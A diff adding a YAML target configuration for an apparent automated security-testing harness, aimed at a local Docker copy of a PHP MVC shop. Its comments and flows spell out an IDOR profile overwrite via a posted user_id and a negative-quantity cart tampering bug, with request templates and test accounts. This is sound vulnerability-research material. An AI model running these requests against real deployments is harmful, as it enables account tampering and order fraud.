@@ -1,0 +1,93 @@
+# Target: tanhongit/new-mvc-shop (elv-repos BELUGA datapoint, CVE-2025-55831).
+# Docker: container "new_mvc_shop-server", port 9100.
+# Run:    ./.venv/bin/python run.py --target tanhongit-new-mvc-shop --no-llm
+#
+# "Quan Chi Koi" - a PHP MVC + MySQL shop. Shopping is GUEST-capable: cart and
+# checkout work on a bare anonymous PHPSESSID, which is what the money flow
+# below exercises.
+#
+# Customer accounts DO exist: public self-registration at /register.php (POST
+# /index.php?controller=register, fields username/email/password/
+# confirmPassword) creates a users row with role_id 0 (customer). The
+# activation e-mail cannot be sent here (SMTP is not configured), but the row
+# is saved before mailing and userLogin() never checks `verified`, so a freshly
+# registered account logs in immediately via the shared login form
+# (POST /admin.php?controller=home&action=login, fields email/password;
+# customers are then redirected to the storefront). The two accounts below were
+# created once through that real signup form - no DB insert, no hand-edited
+# rows - and their ids (1042, 1043) were read from the profile link on the
+# logged-in storefront page.
+#
+# Cross-user surface: the customer profile editor posts to
+# POST /admin.php?controller=user&action=edit with a client-supplied `user_id`
+# form field. The *view* of another user's edit page is guarded by a redirect
+# (so a GET as the attacker is refused), but the handler calls header() without
+# exit and user_update() then trusts the posted user_id, so a direct POST
+# rewrites the victim's profile. The generic write_idor id_in="body" mode
+# covers it with a form-encoded body and an HTML read-back
+# (read_field "html_input:address").
+#
+# Logic-bug surface found by live black-box probing: the add-to-cart handler
+# (POST /cart/add/{id}) trusts a CLIENT-SUPPLIED quantity (number_cart)
+# verbatim. The product form renders it with min="1" in HTML, but the server
+# never re-validates that bound. A negative number_cart is accepted and
+# stored, and the cart page's totals multiply price * quantity straight from
+# that trusted value, so a negative quantity yields a negative line subtotal
+# and a negative cart grand total.
+name: "tanhongit-new-mvc-shop"
+base_url: "http://localhost:9100"
+
+identities:
+  # Real registered customers (see note above). The money flow references
+  # "attacker" by name, so it now runs as a logged-in customer.
+  attacker: { email: "tanh_attacker@example.com", password: "Passw0rd!attacker", user_id: 1042 }
+  victim: { email: "tanh_victim@example.com", password: "Passw0rd!victim", user_id: 1043 }
+
+hints:
+  auth:
+    login_path: "/admin.php?controller=home&action=login"
+    method: "POST"
+    body_template: { email: "{email}", password: "{password}" }
+    body_format: "form"
+    session: "cookie"
+
+  flows:
+    object_ref_write:
+      - endpoint: "POST /admin.php?controller=user&action=edit"
+        id_source: "victim"
+        id_in: "body"
+        id_field: "user_id"
+        body_format: "form"
+        body_template:
+          user_id: 0
+          username: "tanh_victim"
+          email: "tanh_victim@example.com"
+          name: "idor-test"
+          address: "original-address"
+          phone: "123456"
+        write_field: "address"
+        read_path: "/admin.php?controller=user&action=edit&user_id={id}"
+        read_field: "html_input:address"
+    order:
+      # Product id 1 ("hat-huong-duong-chat-luong-gia-re-chin-ngon"). Clear its
+      # cart slot first so the honest baseline and every tampered replay each
+      # start from an empty slot (cart/add overwrites the slot keyed by id).
+      - name: "reset_cart"
+        method: "GET"
+        path: "/cart/delete/1"
+        identity: "attacker"
+      - name: "add"
+        method: "POST"
+        path: "/cart/add/1"
+        form: true
+        identity: "attacker"
+        mutable_field: "number_cart"
+        body:
+          slug: "hat-huong-duong-chat-luong-gia-re-chin-ngon"
+          number_cart: 1
+      - name: "checkout"
+        method: "GET"
+        path: "/cart"
+        identity: "attacker"
+        observe: true
+        totals: true
